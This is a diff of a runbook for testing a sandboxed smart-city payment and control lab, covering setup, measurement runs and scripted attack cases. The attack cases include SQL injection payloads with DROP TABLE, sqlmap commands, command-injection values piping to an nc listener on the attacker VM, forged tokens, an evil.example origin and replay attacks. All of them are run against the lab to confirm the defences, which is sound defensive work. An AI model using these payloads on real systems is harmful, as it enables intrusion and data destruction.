@@ -40,57 +40,127 @@ Run names: `<scenario>-<profile>-<n>`, for example `synflood-hardened-2`. Raw fi
 
 ---
 
-## 0. Environment
+## 0. First run, in order (copy and paste)
 
-### 0.1 Host packages (Manjaro)
+Each `sudo` step says what it changes on the host and how to undo it. Nothing here survives a
+reboot except the six `sc-*` users, file ownership under `run/` and the append-only flag, which
+`sandbox-run.sh cleanup` undoes. Steps 1 to 3 need no root.
+
+**Step 1. Packages** (once). Changes: installs packages. Undo: `pacman -Rs` the same names.
 
 ```
-sudo pacman -S --needed nftables iproute2 tcpdump wireshark-cli conntrack-tools e2fsprogs jq
+sudo pacman -S --needed nftables iproute2 tcpdump wireshark-cli conntrack-tools e2fsprogs jq curl
 python3 -m venv ~/locust-venv && ~/locust-venv/bin/pip install locust
 ```
 
-### 0.2 Build, keys, CA certificate (as your own user, not root)
+**Step 2. Build, test, keys** (your own user).
 
 ```
 ./build.sh && ./test.sh
 ./run.sh provision
-mkdir -p evidence/phase6/raw
-keytool -exportcert -rfc -alias ca -keystore run/banking/trust.p12 -storetype PKCS12 \
-    -storepass:file run/banking/tls.pass -file evidence/phase6/ca.pem
+scripts/check-config-keys.sh
 ```
 
-### 0.3 Rehearsal without root (optional, 2 minutes)
+Expected: `Build OK`, all tests PASS, `Provisioned .../run`, five `ok` lines.
+
+**Step 3. Rehearsal without root** (optional, about 4 minutes; changes nothing outside a private
+namespace, except that `e2e` adds a few payments to `run/`).
 
 ```
-network/rehearse-rootless.sh
+network/rehearse-rootless.sh          # scripts, both rule sets, fail-closed behaviour, teardown
+network/rehearse-rootless.sh e2e      # the five real services, login, payment, probe, LoadClient, 19 attack cases
 ```
 
-Builds the whole lab inside a private user namespace, loads both rule sets, runs the network
-checks and tears everything down. Expected last lines: two `SUMMARY: 37 passed, 0 failed, 1
-skipped` lines and `nothing left behind`. It proves the scripts and rules; it proves nothing
-about systemd sandboxing, performance or the VM.
+Expected: two `SUMMARY: 39 passed, 0 failed, 1 skipped`, only `[PASS]` lines, `nothing left
+behind`; for `e2e` also `SUMMARY: 19 of 19 blocked`. It proves the scripts, the rules and the
+services' addressing. It proves nothing about systemd sandboxing, OS users, performance or the VM.
 
-### 0.4 Lab up, users, services
+**Step 4. Lab up.**
 
 ```
-sudo network/netns-up.sh --profile baseline          # or hardened; step 2 switches as needed
-sudo network/sandbox-run.sh prepare                  # users sc-*, ownership of run/*
-sudo network/sandbox-run.sh all baseline
+sudo network/netns-up.sh --profile hardened
+```
+
+Changes on the host: network namespaces `sc-router`, `sc-dmz`, `sc-safety`, `sc-sandbox`,
+`sc-ot`, `sc-mgmt`, `sc-res`; bridge `sc-wan` with 10.50.0.254 and 10.50.0.101 to .150; route
+10.50.0.0/16 via 10.50.0.1; nftables table `inet sc_wan_guard`; `net.netfilter.nf_log_all_netns=1`
+(old value saved); markers in `/run/sc-netns`. No file outside `/run` is written. Undo:
+`sudo network/netns-down.sh`. If the script fails half-way it stops forwarding and sets the
+bridge down by itself.
+
+**Step 5. Service users and file ownership.**
+
+```
+sudo network/sandbox-run.sh prepare
+```
+
+Changes: creates system users `sc-monitor`, `sc-city`, `sc-crypto`, `sc-emergency`, `sc-banking`,
+`sc-probe` (no login shell, no home); `run/<service>` becomes owned by its user with mode 0700,
+`run/officer` by `sc-probe`, `run/pub` and `run/ca` by root. From now on `./run.sh` (dev
+profile) and `rehearse-rootless.sh e2e` cannot read `run/` until the undo. Undo:
+`sudo network/sandbox-run.sh cleanup` (add `--remove-users` to delete the users).
+
+**Step 6. Start the services.**
+
+```
+sudo network/sandbox-run.sh all hardened
 sudo network/sandbox-run.sh status
-sudo network/sandbox-run.sh seal-audit               # once, after the city has created audit.log
-sudo cp run/banking/seed-users.txt evidence/phase6/raw/ && sudo chown "$USER" evidence/phase6/raw/seed-users.txt
+sudo network/sandbox-run.sh seal-audit
+sudo network/wan-client.sh setup hardened
 ```
 
-Expected: five units `active`, each with its own user, its namespace, `CapEff: 0000000000000000`
-and `NoNewPrivs: 1`. Screenshot **S-01**: output of `sandbox-run.sh status`.
+Changes: five transient systemd units `sc-monitor`, `sc-city`, `sc-crypto`, `sc-emergency`,
+`sc-banking` (same classes and arguments as `./run.sh all`, the monitor with `--headless`, plus
+the JVM options of `network/lib.sh`); `chattr +a` on `run/city/audit.log`; a client directory
+`evidence/phase6/raw/wan-client/` owned by you (CA certificate, a trust store, a copy of the demo
+users' passwords, two client profile files). Undo: `sudo network/sandbox-run.sh stop all`,
+`sudo network/sandbox-run.sh unseal-audit`, `rm -r evidence/phase6/raw/wan-client`.
 
-If a unit does not stay up, `sudo network/sandbox-run.sh logs <service> -n 50` shows why. A JVM
-that dies at start with `Operation not permitted` is hitting the system call filter: start again
-with `sudo SC_SECCOMP=0 network/sandbox-run.sh ...` and note it in the report.
+Expected from `status`: five lines `active`, each with its own user, its namespace,
+`CapEff: 0000000000000000`, `NoNewPrivs: 1`, `Seccomp: 2`. Screenshot **S-01**.
+If a unit does not stay up: `sudo network/sandbox-run.sh logs <service> -n 50`. A JVM that dies
+at start with `Operation not permitted` is hitting the system call filter: start again with
+`sudo SC_SECCOMP=0 network/sandbox-run.sh ...` and note it in the report.
 
-### 0.5 Kali VM on the WAN bridge, pinned to CPUs 10-11
+**Step 7. One request by hand** (your own user; proves the path WAN, router, banking, city).
 
-The bridge `sc-wan` must exist before the VM starts (step 0.4).
+```
+eval "$(network/wan-client.sh env)"      # sets B, CA, U, PW
+J='Content-Type: application/json'
+TOKEN=$(curl -s $CA -X POST $B/api/login -H "$J" -d "{\"user\":\"$U\",\"password\":\"$PW\"}" | jq -r .token)
+curl -s $CA -X POST $B/api/pay -H "$J" -H "Authorization: Bearer $TOKEN" \
+     -d '{"service":"EV_CHARGE","target":"charger-07","amount":100,"method":"FIAT"}' | jq .
+```
+
+Expected: `{"paymentId":..., "state":"COMMITTED", "receipt":{... "status":"EXECUTED" ...},
+"refund":null}`. Screenshot **S-05**.
+
+**Step 8. Isolation check.**
+
+```
+sudo network/verify-isolation.sh | tee evidence/phase6/verify-isolation-hardened.txt
+```
+
+Changes: none that persist (it opens and drops test connections, and runs two short-lived
+units in the crypto sandbox). Expected: `SUMMARY: N passed, 0 failed`. Screenshots **S-03**
+(parts A to C), **S-04** (parts D to F with the counter table). Evidence for criterion 8.
+
+**Step 9. Kali VM** (section 0.1 below), then **one measurement run** (section 1: capture, probe,
+load, attack, collect), then the scenarios of section 2 and the cases of section 3.
+
+**Step 10. Tear-down** (section 6).
+
+```
+sudo network/sandbox-run.sh cleanup
+sudo network/netns-down.sh
+```
+
+### 0.1 Kali VM on the WAN bridge, pinned to CPUs 10-11
+
+The bridge `sc-wan` must exist before the VM starts (step 4). Changes on the host: one more port
+on `sc-wan` (the VM's NIC), CPU affinity of the VM's threads. Undo: shut the VM down or detach
+the NIC (`virsh detach-interface kali bridge --config`). While the NIC is attached,
+`netns-down.sh` keeps the bridge (down, without host address) and the guard table.
 
 libvirt / virt-manager:
 
@@ -120,30 +190,41 @@ ping -c 3 10.50.0.1
 curl -sk -o /dev/null -w '%{http_code}\n' https://10.50.10.2:8443/api/balance       # expected 401
 ```
 
-Copy the Locust file and the CA certificate to Kali from the host (the host may open connections
-into the lab; the reverse is blocked by the guard):
+Copy the Locust file, the CA certificate and one demo account to Kali from the host (the host
+may open connections into the lab; the reverse is blocked by the guard):
 
 ```
-scp network/locustfile.py evidence/phase6/ca.pem kali@10.50.0.50:
+W=evidence/phase6/raw/wan-client
+head -n 1 $W/banking/seed-users.txt > /tmp/kali-user.txt
+scp network/locustfile.py $W/ca.pem /tmp/kali-user.txt kali@10.50.0.50:
 ```
 
-The CPU layout is part of the method (spec 8.1): city and emergency on CPUs 0-3, banking 4-7,
-crypto 8, monitor and probes 9, Kali 10-11. State it in the report.
+CPU layout, part of the method (spec 8.1) and to be stated in the report: city, emergency and
+the probe on CPUs 0-3, banking 4-7, crypto 8, monitor 9, the legitimate load generator 8-9
+(`wan-client.sh load`), Kali 10-11. No load or flood generator shares a core with city,
+emergency or the probe.
 
-### 0.6 Isolation check (once per profile)
+### 0.2 Who runs where
 
-```
-sudo network/verify-isolation.sh | tee evidence/phase6/verify-isolation-<profile>.txt
-```
+| Tool | Runs | Identity and files | Source address seen by the router |
+|---|---|---|---|
+| The five services | `sandbox-run.sh all`, one unit each | `sc-<service>`, `run/<service>` | 10.50.<zone>.2 |
+| `AvailabilityProbe` (Emergency Override) | `sandbox-run.sh probe`, namespace `sc-safety` | `sc-probe`, `run/officer` (certificate `officer-01`), officer login from `run/emergency/seed-officers.txt` (read by root, passed in the environment) | 10.50.20.9 (never crosses the router; metric datagrams to the monitor do) |
+| Telemetry probe | inside the monitor (10 Hz, 120 s window) | `sc-monitor`, monitor identity | 10.50.50.2 |
+| `LoadClient` | `wan-client.sh load`, namespace `sc-res`, as you | client directory | 10.50.0.151 to .200, one per resident (flood option: .201 to .250) |
+| Locust `LegitResident` | host, as you | client directory | 10.50.0.101 to .150 (`SC_SOURCES`) |
+| `AttackClient` | `attack-run.sh`, each case from its position | see `attack-run.sh list` | 10.50.0.254, 10.50.10.2 or 10.50.30.2 |
+| curl, Burp, Nmap, hping3, sqlmap, Locust `FloodUser` | Kali VM | one demo account | 10.50.0.50 |
 
-Expected: `SUMMARY: N passed, 0 failed`. Screenshots **S-03** (parts A to C), **S-04** (parts D
-to F with the counter table). This is the evidence for acceptance criterion 8.
+`AttackClient all` and `RunExperiment` are dev-profile tools: the first plays every attacker
+position from one process, the second starts its own services on loopback addresses. In the
+netns profile they are replaced by `attack-run.sh` and by the procedure of section 1.
 
 ---
 
 ## 1. One measurement run (the procedure every scenario of section 2 uses)
 
-Timeline: capture starts at T-5 s, probes and legitimate load at T0, attack at T0+20 s for 120 s,
+Timeline: capture starts at T-5 s, probe and legitimate load at T0, attack at T0+20 s for 120 s,
 everything stops at T0+150 s. The first 20 s are warm-up and are discarded (spec 8.1).
 
 1. **Profile and clean state** (terminal 1, host):
@@ -153,51 +234,64 @@ everything stops at T0+150 s. The first 20 s are warm-up and are discarded (spec
    sudo network/netns-up.sh --profile $P
    sudo ip netns exec sc-router conntrack -F
    sudo network/sandbox-run.sh all $P
+   sudo network/wan-client.sh setup $P
    ```
    `netns-up.sh` reloads the rule set (counters and meters start at 0) and the tc configuration.
    Flushing conntrack removes half-open entries of the previous run (in baseline they live 120 s).
+   Before the first run of each scenario also give the residents fresh accounts (a 120 s run
+   spends about 15 % of a resident's balance): `sudo network/sandbox-run.sh reset-bank $P`.
 2. **Capture** (terminal 2, host):
    ```
    sudo network/capture.sh $RUN 160
    ```
-3. **Availability probes** (terminals 3 and 4, host). Emergency Override is probed from the
-   officer station (10.50.20.9, user `sc-probe`, certificate `officer-01`), telemetry with the
-   monitor identity from the Mgmt zone, each at 10 Hz with a 250 ms deadline:
+3. **Availability probe** (terminal 3, host): Emergency Override from the officer station at
+   10 Hz with a 250 ms deadline, per-probe rows to `run/officer/$RUN/emergency.csv`:
    ```
-   sudo network/sandbox-run.sh exec probe $P -- /usr/bin/java -Djava.net.preferIPv4Stack=true \
-        -cp out/main:lib/h2-2.3.232.jar tr.smartcity.tools.AvailabilityProbe \
-        config/netns.properties <arguments: emergency override, 150 s, CSV to run/officer/$RUN-override.csv>
-   sudo network/sandbox-run.sh exec monitor $P -- /usr/bin/java -Djava.net.preferIPv4Stack=true \
-        -cp out/main:lib/h2-2.3.232.jar tr.smartcity.tools.AvailabilityProbe \
-        config/netns.properties <arguments: telemetry, 150 s, CSV to run/monitor/$RUN-telemetry.csv>
+   sudo network/sandbox-run.sh probe $P -- --seconds 150 --csv run/officer/$RUN
    ```
-   The command-line arguments of `AvailabilityProbe` are those of plan Task 4.3; its `main` was
-   not in the tree when this runbook was written, so fill the two placeholders from its usage
-   text. With `baseline` use `config/netns-baseline.properties`.
+   It prints one line per second and ends with
+   `SUMMARY emergency attempts=... ok=... late=... failed=... availability=...%`.
    A probe counts as failed if it is late (over 250 ms from its scheduled time), unanswered,
-   answered with an error, or could not be sent.
-4. **Legitimate load** (terminal 5, host): 50 residents, 200 requests/s offered, one source
-   address per resident. Primary tool `LoadClient` (open loop, plan Task 5.2), second tool Locust:
+   answered with an error or with a receipt that is not a fresh `EXECUTED` receipt for the
+   command that was sent, or could not be sent.
+   Telemetry is probed by the monitor itself (Mgmt zone, monitor identity, same rate and
+   deadline): column `telemetry_avail_pct` of `run/monitor/metrics.csv`, a sliding 120 s window.
+   The value to report is the row whose `ts_ms` is the end of the attack window (T0+140 s).
+   `--telemetry` of the probe is a dev-profile option: one process cannot be in two zones.
+4. **Legitimate load** (terminal 4, host): 50 residents, 200 requests/s offered, one source
+   address per resident. Primary tool `LoadClient` (open loop, verifies every receipt):
    ```
-   java -cp out/main:lib/h2-2.3.232.jar tr.smartcity.tools.LoadClient --rate 200 --users 50 \
-        --seconds 120 --warmup 20 --mix ev=70,transit=15,utility=10,crypto=5 --seed 1 \
-        --out evidence/phase6/raw/$RUN-load.csv        # plus its options for URL, CA, users file, source range
-   # or
-   SC_USERS=evidence/phase6/raw/seed-users.txt SC_CA=evidence/phase6/ca.pem SC_SOURCES=101-150 \
+   sudo network/wan-client.sh load --rate 200 --users 50 --seconds 120 --warmup 20 \
+        --mix ev=70,transit=15,utility=10,crypto=5 --seed 1 \
+        --out evidence/phase6/raw/$RUN-load.csv --summary evidence/phase6/raw/$RUN-load.txt
+   ```
+   It logs the 50 residents in first (password hashing is slow by design), prints `MEASURE_START <epoch ms>` when the
+   warm-up ends (start the attack then), and at the end the table per flow (sent, ok, p50, p95,
+   p99) and the line `offered ... successful ... errors ... legitimate requests refused ...
+   (429: ..., 503: ...), pending ...`. Second, independent tool (closed loop), for one run per
+   condition:
+   ```
+   W=evidence/phase6/raw/wan-client
+   SC_USERS=$W/banking/seed-users.txt SC_CA=$W/ca.pem SC_SOURCES=101-150 \
    ~/locust-venv/bin/locust -f network/locustfile.py LegitResident --headless -u 50 -r 50 \
         -H https://10.50.10.2:8443 -t 140s --csv evidence/phase6/raw/$RUN-legit --csv-full-history --only-summary
    ```
-   Use the same tool for the same scenario in both profiles.
-5. **Attack** (Kali), started 20 s after step 4, exactly as given in section 2.
+5. **Attack** (Kali), started when `MEASURE_START` appears, exactly as given in section 2.
 6. **Stop and collect** (host), after the capture has ended:
    ```
    sudo network/tc-qos.sh show > evidence/phase6/raw/$RUN-tc.txt
    sudo ip netns exec sc-router nft list counters table inet sc_filter > evidence/phase6/raw/$RUN-counters.txt
    sudo journalctl -k --since -4min -g 'sc-drop' --no-pager > evidence/phase6/raw/$RUN-kernel.txt
-   sudo cp run/officer/$RUN-override.csv run/monitor/$RUN-telemetry.csv run/monitor/metrics.csv evidence/phase6/raw/ 2>/dev/null
-   for s in banking city emergency; do sudo network/sandbox-run.sh logs $s --since -4min > evidence/phase6/raw/$RUN-$s.log; done
+   sudo cp run/officer/$RUN/emergency.csv evidence/phase6/raw/$RUN-emergency.csv
+   sudo cp run/monitor/metrics.csv evidence/phase6/raw/$RUN-metrics.csv
+   for s in banking city emergency monitor; do sudo network/sandbox-run.sh logs $s --since -4min > evidence/phase6/raw/$RUN-$s.log; done
    sudo chown -R "$USER" evidence/phase6
    ```
+   `metrics.csv` has one row per second with the columns `ts_ms, pay_p50_ms, pay_p95_ms,
+   pay_p99_ms, offered_rps, ok_rps, err_pct, legit_rejected_pct, cmd_p95_ms,
+   emergency_avail_pct, telemetry_avail_pct, alerts, rejected_datagrams` (empty where there is no
+   value). It is the monitor's view; the report's latency and rejection figures come from the
+   load tool, the availability figures from the probe summary and from `telemetry_avail_pct`.
 7. **SYN rates from the capture** (fills the two SYN columns of the table):
    ```
    tshark -r evidence/phase6/raw/$RUN-wan.pcap -q -z 'io,stat,1,tcp.flags.syn==1 && tcp.flags.ack==0 && tcp.dstport==8443'
@@ -208,7 +302,11 @@ everything stops at T0+150 s. The first 20 s are warm-up and are discarded (spec
 
 Dashboard: for one run per scenario and profile, start the monitor with `--gui` (header of
 `sandbox-run.sh`) and take the screenshot at about T0+80 s. Otherwise the monitor runs headless
-and `run/monitor/metrics.csv` holds the same figures per second.
+and `metrics.csv` holds the same figures per second. If the audit panel shows MISMATCH after an
+experiment in which the witness refused a checkpoint, investigate, then acknowledge with
+`sudo network/sandbox-run.sh stop monitor; sudo network/sandbox-run.sh exec monitor --
+/usr/bin/java -cp out/main:lib/h2-2.3.232.jar tr.smartcity.monitoring.MonitorMain
+config/netns.properties --ack-conflicts`, and start the monitor again.
 
 ---
 
@@ -286,7 +384,9 @@ locust -f locustfile.py FloodUser --headless -u 400 -r 200 -H https://10.50.10.2
 | Hardened | The router admits at most 20 tracked connections from 10.50.0.50; the token bucket answers the rest with `429` (20 requests/s per source, burst 40). Legitimate residents, each on its own address, stay inside their buckets. Flood status table: mostly `429` and `no response`. |
 
 Record the flood's offered rate (`Requests/s`, Aggregated row of `httpflood-*_stats.csv`) and
-its status table. Screenshot **S-30** Locust summary on Kali, **S-31** dashboard.
+its status table. Cross-check without Kali (same position on the WAN, addresses 10.50.0.201..):
+add `--flood 256 --flood-sources 1` to the `wan-client.sh load` line; LoadClient then prints the
+share of flood requests that got past 429/503. Screenshot **S-30** Locust summary on Kali, **S-31** dashboard.
 
 One extra run, hardened only, `SC_FLOOD_USERNAMES=seeded`: shows the account lock-out being used
 against residents who log in during the flood. Report it as a residual risk if residents are
@@ -319,18 +419,41 @@ carry the same timestamp:
    before and after (`sudo tail -n 1 run/city/audit.log | cut -d'|' -f1`) and the alert row in
    the dashboard or `metrics.csv`.
 
-Session for the cases below (Kali; the password is in `seed-users.txt`, copy one line by hand):
+The scripted cases. `tools.AttackClient` has 19 cases; in the netns profile each runs from the
+position its attacker holds (`sudo network/attack-run.sh list`). Run them all once per profile
+with a capture, and keep the output:
+
+```
+sudo SC_SNAPLEN=0 network/capture.sh attack-$P 120 &
+sudo network/attack-run.sh all $P | tee evidence/phase6/attack-$P.txt
+```
+
+Expected: 19 lines `BLOCKED`, each with the server's reply and, where the city audited the
+rejection, `[audit #N]`; last line `SUMMARY: 19 of 19 blocked`. Screenshot **S-39**. The cases
+E1 to E6 below repeat the important ones by hand from Kali, with Kali's own tools, which is what
+the brief asks for; where a case needs a position inside a zone it names the `attack-run.sh`
+case instead.
+
+Session for the manual cases (Kali; `kali-user.txt` holds one line `user password`):
 
 ```
 B=https://10.50.10.2:8443; CA="--cacert ca.pem"; J='Content-Type: application/json'
-TOKEN=$(curl -s $CA -X POST $B/api/login -H "$J" -d '{"user":"res001","password":"<password of res001>"}' | jq -r .token)
+read -r U PW < kali-user.txt
+TOKEN=$(curl -s $CA -X POST $B/api/login -H "$J" -d "{\"user\":\"$U\",\"password\":\"$PW\"}" | jq -r .token)
 curl -s $CA -X POST $B/api/pay -H "$J" -H "Authorization: Bearer $TOKEN" \
-     -d '{"service":"EV_CHARGE","target":"charger-07","amount":1,"method":"FIAT"}' | jq .
+     -d '{"service":"EV_CHARGE","target":"charger-07","amount":100,"method":"FIAT"}' | jq .
 ```
 
-Expected for the legitimate request: HTTP 200 with a payment id and the city's signed receipt
-(`status":"EXECUTED"`). The field names follow spec section 6; if `ApiHandlers` names the token
-field differently, adjust `.token`.
+The API (`banking/ApiHandlers.java`): `POST /api/login {user, password}` answers
+`{token, expiresInSec}`; `POST /api/pay {service, target, amount, method [, asset] [, txRef]}`
+with the optional header `Idempotency-Key` answers `200 {paymentId, state, receipt, refund}`
+when `COMMITTED`, `202` with the same shape while the outcome is pending, `409` with the same
+shape plus `error` when `RELEASED`; `GET /api/balance`, `GET /api/history`,
+`GET /api/payment?id=ID`, `POST /api/logout`. A `CRYPTO` payment must carry `txRef`. Errors are
+`{"error":"code"}` with the codes `bad_json`, `bad_request`, `invalid_credentials`,
+`unauthorized`, `forbidden_origin`, `not_found`, `method_not_allowed`, `body_too_large`,
+`unsupported_media_type`. Expected for the legitimate request above: HTTP 200, `state`
+`COMMITTED`, `receipt.status` `EXECUTED`.
 
 Burp Suite alternative for E1 to E4: Proxy listener on 127.0.0.1:8080, `curl -x
 http://127.0.0.1:8080 -k ...` once to get the request into HTTP history, "Send to Repeater",
@@ -342,10 +465,10 @@ then edit and resend. Screenshot the Repeater request and response panes.
 |---|---|
 | E1a command | Packet replay. Record your own valid payment: `sudo tcpdump -i eth1 -w legit.pcap host 10.50.10.2 and port 8443 &`, run the `curl ... /api/pay` above, stop tcpdump. Then `sudo tcpreplay -i eth1 legit.pcap`. |
 | Expected | No second payment. The replayed SYN opens nothing usable: the replayed handshake and records belong to a finished TCP connection and to TLS keys the server no longer holds, so the server answers with RST or ignores the segments. `curl -s $CA $B/api/history -H "Authorization: Bearer $TOKEN"` lists the payment once; the audit log has one record for it. |
-| E1b command | Replay at the HTTP layer after the session ended: wait 16 minutes (session lifetime 15 min) or log in again elsewhere, then resend the identical `curl ... /api/pay` with the old token. |
-| Expected | `401`. A request replayed inside the session lifetime with a valid token is a new payment by the same resident, by design: the anti-replay of constraint 4 protects the command channel banking to city, which Kali cannot reach (E5). |
-| E1c command | Replay of a signed command envelope from inside the DMZ (the attacker who already owns the DMZ host): `sudo network/sandbox-run.sh exec banking -- /usr/bin/java -cp out/main:lib/h2-2.3.232.jar tr.smartcity.tools.AttackClient replay` (plan Task 5.1; plus `stale-timestamp`, `sequence-rewind`). |
-| Expected | `BLOCKED`; receipt `REJECTED` with reason `REPLAY_NONCE` (or `STALE_TIMESTAMP`, `REPLAY_SEQUENCE`). |
+| E1b command | Replay at the HTTP layer. (1) Send the payment with `-H 'Idempotency-Key: demo-key-0001'` six times. (2) `curl -s $CA -X POST $B/api/logout -H "Authorization: Bearer $TOKEN"`, then resend the identical payment with the old token. (3) A `CRYPTO` payment with `"txRef":"KALIdemo0001"` twice. |
+| Expected | (1) One payment: the same `paymentId` every time (200, or 202 while the first is still in flight), charged once (`/api/balance`). Scripted: `attack-run.sh double-spend-retry`. (2) `401 unauthorized`. (3) Second use `409 {"error":"tx_ref_reused"}`; scripted: `crypto-txref-reuse`. A request replayed inside the session without an idempotency key is a new payment by the same resident, by design: the anti-replay of constraint 4 protects the command channel banking to city, which Kali cannot reach (E5). |
+| E1c command | Replay of a signed command envelope from inside the DMZ (the attacker who already owns the banking host), on the host: `sudo network/attack-run.sh replay`, then `stale-timestamp`, `future-timestamp`, `sequence-rewind`. |
+| Expected | `BLOCKED      replay   first: EXECUTED; replayed: REJECTED/REPLAY_NONCE  [audit #N]`; the others `REJECTED/STALE_TIMESTAMP` and `REJECTED/REPLAY_SEQUENCE`. |
 | Artefacts | pcap: WAN capture with `tcp.flags.reset == 1 \|\| tcp.analysis.retransmission`; OT capture for E1c (`tcp.port == 9443`). Log: banking for E1a/b, city for E1c. Audit: one `EXECUTED` record for E1a; the `REJECTED` record with its index for E1c. |
 | Screenshot | **S-40** Wireshark with the replayed segments and the RSTs; **S-41** audit line of E1c. |
 
@@ -354,13 +477,13 @@ then edit and resend. Screenshot the Repeater request and response panes.
 | | |
 |---|---|
 | E2a command | Modified body: resend the payment with `"target":"charger-99"` (unknown device), with `"amount":-5`, with `"service":"EMERGENCY_OVERRIDE","target":"corridor-a"`, and with an extra field `"issuer":"emergency"`. |
-| Expected | `400` each time with a JSON `{error}` and no stack trace or SQL text; balance unchanged. The resident API cannot name a command type: `service` is one of three values and banking chooses the command. |
+| Expected | `400 {"error":"bad_request"}` for the negative amount, the foreign service and the extra field; for the well-formed but unknown device either `400` or `409` with `state` `RELEASED` (the city refused it, nothing is charged). No stack trace or SQL text; balance unchanged. The resident API cannot name a command type: `service` is one of three values, unknown fields are refused, and banking chooses the command. |
 | E2b command | Forged session token: `-H "Authorization: Bearer $(head -c 32 /dev/urandom \| base64)"`, and the real token with one character changed. |
-| Expected | `401`. |
+| Expected | `401 {"error":"unauthorized"}`. |
 | E2c command | Forged command to the city from outside: `openssl s_client -connect 10.50.40.2:9443 </dev/null` |
 | Expected | Timeout: no route through the router (same as E5). |
-| E2d command | Forged signature from inside the DMZ: `AttackClient forged-signature` and `stolen-token-other-key`, run as in E1c. |
-| Expected | `BLOCKED`, receipt `REJECTED` with `BAD_SIGNATURE` / `BAD_TOKEN`; the genuine command sent afterwards with the same nonce is accepted (the forgery did not burn it). |
+| E2d command | Forged signature from inside the DMZ, on the host: `sudo network/attack-run.sh forged-signature` and `sudo network/attack-run.sh stolen-token-other-key`. |
+| Expected | `BLOCKED`, `REJECTED/BAD_SIGNATURE` (altered target, and the attacker's own key) and `REJECTED/BAD_TOKEN`, each with its audit index. |
 | Artefacts | pcap: short TLS exchange on 8443 ending in FIN (E2a, E2b); unanswered SYNs to 10.50.40.2 on the WAN capture and nothing on the OT capture (E2c); `tcp.port == 9443` on the OT capture (E2d). Log: banking `400`/`401` lines; city rejection line. Audit: index unchanged for E2a to E2c; `REJECTED` record for E2d. |
 | Screenshot | **S-42** Repeater or terminal with the four `400` answers; **S-43** audit record `BAD_SIGNATURE`. |
 
@@ -368,16 +491,16 @@ then edit and resend. Screenshot the Repeater request and response panes.
 
 | | |
 |---|---|
-| E3a command | Resident reads another resident: `curl -s $CA "$B/api/history?user=res002" -H "Authorization: Bearer $TOKEN"` and the same for `/api/balance`. |
-| Expected | Own data only or `403`; never data of `res002`. (Adjust the parameter name to `ApiHandlers`; the point is that the user comes from the session, not from the request.) |
-| E3b command | Resident acts as merchant: pay for a target outside a resident's scope with a merchant-only parameter if the API has one; log in as `mer01` and request a target that is not assigned to it. |
-| Expected | `403`. |
+| E3a command | Resident reads another resident. `/api/history` and `/api/balance` take no user parameter (the user is the session's), so the attempt is on the one endpoint that takes an identifier: `curl -s $CA "$B/api/payment?id=<paymentId of another resident>" -H "Authorization: Bearer $TOKEN"` (take the id from the host's step 7 payment), and `curl -s $CA "$B/api/history?user=res002" -H "Authorization: Bearer $TOKEN"`. |
+| Expected | `404 {"error":"not_found"}`, the same answer as for an id that does not exist; the history call returns the caller's own payments only. Scripted: `attack-run.sh resident-reads-other`. |
+| E3b command | Merchant outside its targets: log in as a merchant (`grep '^mer01 ' evidence/phase6/raw/wan-client/banking/seed-users.txt` on the host) and request `/api/payment?id=` of a payment on a target that is not assigned to it; `GET /api/history`. |
+| Expected | `404 not_found`; the history lists payments on the merchant's own targets only. |
 | E3c command | Resident acts as officer: `curl -m 5 -sk https://10.50.20.2:9543/` and `openssl s_client -connect 10.50.20.2:9543 </dev/null`. |
 | Expected | Timeout: the emergency service is not reachable from the WAN at all (router), would require the client certificate `officer-01` (TLS) and an officer login (application). Three independent layers. |
-| E3d command | Confused deputy through the bank, from inside the DMZ: `AttackClient out-of-scope` and `resident-as-officer` (banking's key and token used for `EMERGENCY_OVERRIDE` and `THROTTLE_METER`). |
-| Expected | `BLOCKED`, `REJECTED` with `OUT_OF_SCOPE`. |
+| E3d command | Confused deputy through the bank, on the host: `sudo network/attack-run.sh out-of-scope` (the bank's payment key and token used for `EMERGENCY_OVERRIDE` and `THROTTLE_METER`, from inside the DMZ) and `sudo network/attack-run.sh resident-as-officer` (from the WAN). |
+| Expected | `BLOCKED`, `REJECTED/OUT_OF_SCOPE` twice with an audit index; and `via the bank: HTTP 400 {"error":"bad_request"}; directly: connection refused ...`. |
 | E3e command | Cross-site request: add `-H 'Origin: https://evil.example'` to the payment; send the token as a cookie instead of the header. |
-| Expected | `403` for the foreign origin; `401` for the cookie (tokens are accepted in `Authorization` only). |
+| Expected | `403 {"error":"forbidden_origin"}`; `401 {"error":"unauthorized"}` for the cookie (tokens are accepted in `Authorization` only). Scripted: `attack-run.sh xsrf-origin`. |
 | Artefacts | pcap: WAN capture, SYNs to 10.50.20.2:9543 with no answer; kernel log `sc-drop-wan: IN=rt-wan OUT=rt-safety SRC=10.50.0.50 DST=10.50.20.2 ... DPT=9543`. Log: banking `403` lines. Audit: `OUT_OF_SCOPE` record for E3d; unchanged index otherwise. |
 | Screenshot | **S-44** the `403`/`401` answers; **S-45** kernel log line and `cnt_drop_wan`. |
 
@@ -386,14 +509,14 @@ then edit and resend. Screenshot the Repeater request and response panes.
 | | |
 |---|---|
 | E4a command | `curl -s $CA -X POST $B/api/login -H "$J" -d "{\"user\":\"' OR '1'='1' --\",\"password\":\"' OR '1'='1\"}"` and `{"user":"res001'; DROP TABLE users;--","password":"x"}` |
-| Expected | `401` with the same body and similar timing as a wrong password; afterwards the legitimate login still works (table intact). |
+| Expected | `401 {"error":"invalid_credentials"}`, the same body and similar timing as a wrong password; afterwards the legitimate login still works (table intact). Scripted: `attack-run.sh sqli-login`, `sqli-target`. |
 | E4b command | `sqlmap -u "$B/api/login" --data '{"user":"a*","password":"b*"}' --headers "$J" --batch --level 2 --risk 1 --delay 0.3 --threads 1 --keep-alive --timeout 10 --flush-session --output-dir sqlmap-out` then the same against `/api/pay` with `--headers "$J\nAuthorization: Bearer $TOKEN"` and `--data '{"service":"EV_CHARGE","target":"charger-07*","amount":1,"method":"FIAT"}'`. |
 | Why these options | `--risk 1` keeps to payloads that only read; no `--dump`, `--os-shell` or `--sql-shell`; one thread with a delay on a kept-alive connection stays under the token bucket and the router's connection limit, so the answer comes from the SQL layer and not from a limiter; `*` marks the JSON values as the injection points. |
 | Expected | "all tested parameters do not appear to be injectable". The run takes minutes and produces `401`/`400` only. |
 | E4c command | Command injection in an identifier: targets `charger-01; id`, `charger-01$(id)`, `` charger-01`id` ``, `charger-01 \| nc 10.50.0.50 4444`, with `nc -lvnp 4444` listening on Kali. |
-| Expected | `400` (the target must match `[a-z0-9-]{1,40}`); nothing connects to the listener. No service ever starts a shell, and the DMZ may not open connections to the WAN in any case. |
